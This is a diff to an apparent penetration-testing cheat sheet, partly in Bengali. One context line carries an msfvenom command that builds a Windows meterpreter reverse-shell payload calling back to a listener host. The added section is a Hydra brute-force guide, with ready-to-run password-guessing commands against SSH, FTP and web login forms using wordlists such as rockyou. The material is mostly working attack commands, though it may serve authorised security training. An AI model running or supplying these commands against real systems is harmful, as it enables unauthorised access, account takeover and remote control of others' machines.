@@ -307,9 +307,34 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.142.128 LPORT=4444
 ```
 
 
+## Brute Force Attack ##
 
+## 1. Basic Command Syntax ##
 
+```bash
+hydra [OPTIONS] <target_ip_or_domain> <protocol>
+```
+## 2. SSH (Single User, Password List) ##
+SSH (একটি ইউজারনেম ও পাসওয়ার্ড লিস্ট)
 
+```bash
+hydra -l admin -P /usr/share/wordlists/rockyou.txt -t 4 192.168.1.10 ssh
+```
+
+## 3. FTP (Username List & Password List) ##
+FTP (ইউজারনেম লিস্ট ও পাসওয়ার্ড লিস্ট)
+
+```bash
+hydra -L users.txt -P passwords.txt 192.168.1.10 ftp
+```
+
+## 4. HTTP POST Form (Web Login Page) ##
+HTTP POST Form (ওয়েব লগইন পেজ)
+এর জন্য লগইন পাথ, রিকোয়েস্ট বডি (^USER^ এবং ^PASS^ ব্যবহার করে) এবং ভুল লগইনে যে এরর মেসেজ আসে তা উল্লেখ করতে হয়
+
+```bash
+hydra -l admin -P passwords.txt example.com http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid credentials"
+```
 
 
 
